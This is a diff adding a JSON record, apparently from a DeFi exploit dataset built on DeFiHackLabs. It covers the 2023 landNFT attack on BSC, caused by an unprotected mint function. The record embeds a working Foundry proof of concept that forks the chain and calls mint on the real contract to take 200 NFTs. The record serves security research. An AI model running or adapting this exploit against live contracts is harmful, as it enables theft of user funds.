@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230514_landnft",
+  "slug": "landnft_lackofpermissio",
+  "vuln_type": "Lack of permission control",
+  "protocol_name": "landNFT",
+  "attack_date": "2023-05-14",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "landNFT - Lack of permission control - Lost: 149,616 $BUSD - Lost: 149,616 $BUSD",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : 200 land NFT => 28,601 $XQJ  => 149,616 $BUSD\n// Attack Tx : https://bscscan.com/tx/0xe4db1550e3aa78a05e93bfd8fbe21b6eba5cce50dc06688949ab479ebed18048\n// @Analysis\n// https://twitter.com/BeosinAlert/status/1658000784943124480?cxt=HHwWgMDU_b27s4IuAAAA\n// https://twitter.com/BeosinAlert/status/1658002030953365505?cxt=HHwWgoDQvYGEtIIuAAAA\n// @Summary\n// Vulnerability: lack of permission control on mint\n\ninterface IMiner {\n    function mint(address[] memory to, uint256[] memory value) external;\n}\n\ncontract ContractTest is Test {\n    IERC721 landNFT = IERC721(0x1a62fe088F46561bE92BB5F6e83266289b94C154);\n    IMiner minerContract = IMiner(0x2e599883715D2f92468Fa5ae3F9aab4E930E3aC7);\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 28_208_132);\n        cheats.label(address(landNFT), \"landNFT\");\n        cheats.label(address(minerContract), \"Miner\");\n    }\n\n    function testExploit() public {\n        emit log_named_uint(\"Attacker amount of NFT land before mint\", landNFT.balanceOf(address(this)));\n\n        address[] memory to = new address[](1);\n        to[0] = address(this);\n        uint256[] memory amount = new uint256[](1);\n        amount[0] = 200;\n        minerContract.mint(to, amount);\n\n        emit log_named_uint(\"Attacker amount of NFT land after mint\", landNFT.balanceOf(address(this)));\n    }\n\n    function onERC721Received(address, address, uint256, bytes memory) external returns (bytes4) {\n        return this.onERC721Received.selector;\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-05/landNFT_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "149,616 $BUSD"
+  }
+}
